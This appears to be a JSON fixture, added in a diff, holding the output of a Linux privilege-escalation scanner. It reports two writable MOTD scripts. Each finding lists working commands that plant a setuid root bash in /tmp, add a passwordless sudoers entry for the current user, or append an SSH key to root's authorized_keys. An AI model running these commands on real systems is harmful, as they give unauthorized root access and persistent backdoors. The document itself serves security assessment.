@@ -1,0 +1,91 @@
+{
+  "os": "linux",
+  "total": 2,
+  "findings": [
+    {
+      "type": "motd_writable",
+      "severity": "CRITICAL",
+      "description": "runs as root on every SSH login",
+      "motd_path": "/etc/update-motd.d/00-header",
+      "commands": [
+        "echo 'cp /bin/bash /tmp/rootbash && chmod +s /tmp/rootbash' >> /etc/update-motd.d/00-header",
+        "# Trigger: exit and SSH in again (PAM runs MOTD scripts as root)",
+        "/tmp/rootbash -p",
+        "echo 'echo \"$(whoami) ALL=(ALL) NOPASSWD:ALL\" >> /etc/sudoers' >> /etc/update-motd.d/00-header",
+        "# Or add SSH key: echo 'mkdir -p /root/.ssh && cat ~/.ssh/id_rsa.pub >> /root/.ssh/authorized_keys' >> /etc/update-motd.d/00-header"
+      ],
+      "primary_command": [
+        "echo 'cp /bin/bash /tmp/rootbash && chmod +s /tmp/rootbash' >> /etc/update-motd.d/00-header"
+      ],
+      "other_commands": [
+        "# Trigger: exit and SSH in again (PAM runs MOTD scripts as root)",
+        "/tmp/rootbash -p",
+        "echo 'echo \"$(whoami) ALL=(ALL) NOPASSWD:ALL\" >> /etc/sudoers' >> /etc/update-motd.d/00-header",
+        "# Or add SSH key: echo 'mkdir -p /root/.ssh && cat ~/.ssh/id_rsa.pub >> /root/.ssh/authorized_keys' >> /etc/update-motd.d/00-header"
+      ],
+      "certainty": "conditional",
+      "mitre_attack": "T1546 - Event Triggered Execution",
+      "cis_control": "CIS Control 4.1 - Establish and Maintain a Secure Configuration Process"
+    },
+    {
+      "type": "motd_writable",
+      "severity": "CRITICAL",
+      "description": "runs as root on every SSH login",
+      "motd_path": "/etc/update-motd.d/10-help-text",
+      "commands": [
+        "echo 'cp /bin/bash /tmp/rootbash && chmod +s /tmp/rootbash' >> /etc/update-motd.d/10-help-text",
+        "# Trigger: exit and SSH in again (PAM runs MOTD scripts as root)",
+        "/tmp/rootbash -p",
+        "echo 'echo \"$(whoami) ALL=(ALL) NOPASSWD:ALL\" >> /etc/sudoers' >> /etc/update-motd.d/10-help-text",
+        "# Or add SSH key: echo 'mkdir -p /root/.ssh && cat ~/.ssh/id_rsa.pub >> /root/.ssh/authorized_keys' >> /etc/update-motd.d/10-help-text"
+      ],
+      "primary_command": [
+        "echo 'cp /bin/bash /tmp/rootbash && chmod +s /tmp/rootbash' >> /etc/update-motd.d/10-help-text"
+      ],
+      "other_commands": [
+        "# Trigger: exit and SSH in again (PAM runs MOTD scripts as root)",
+        "/tmp/rootbash -p",
+        "echo 'echo \"$(whoami) ALL=(ALL) NOPASSWD:ALL\" >> /etc/sudoers' >> /etc/update-motd.d/10-help-text",
+        "# Or add SSH key: echo 'mkdir -p /root/.ssh && cat ~/.ssh/id_rsa.pub >> /root/.ssh/authorized_keys' >> /etc/update-motd.d/10-help-text"
+      ],
+      "certainty": "conditional",
+      "mitre_attack": "T1546 - Event Triggered Execution",
+      "cis_control": "CIS Control 4.1 - Establish and Maintain a Secure Configuration Process"
+    }
+  ],
+  "schema_version": 2,
+  "tool_version": "1.0.0",
+  "coverage": {
+    "sections_parsed": 1,
+    "modules_total": 30,
+    "modules_matched": 11,
+    "modules_without_section": [
+      "sudo",
+      "sudo_cve",
+      "suid",
+      "capabilities",
+      "doas",
+      "cron",
+      "shadow_readable",
+      "path_hijack",
+      "pythonpath",
+      "ld_preload",
+      "nfs",
+      "logrotate",
+      "mysql_udf",
+      "docker_sock",
+      "credentials",
+      "service_binary",
+      "ssh_keys",
+      "screen_exploit",
+      "kernel_exploit"
+    ],
+    "truncated_suspicion": false
+  },
+  "gtfobins": {
+    "source": "",
+    "snapshot_date": "",
+    "entries": 426,
+    "notes": ""
+  }
+}
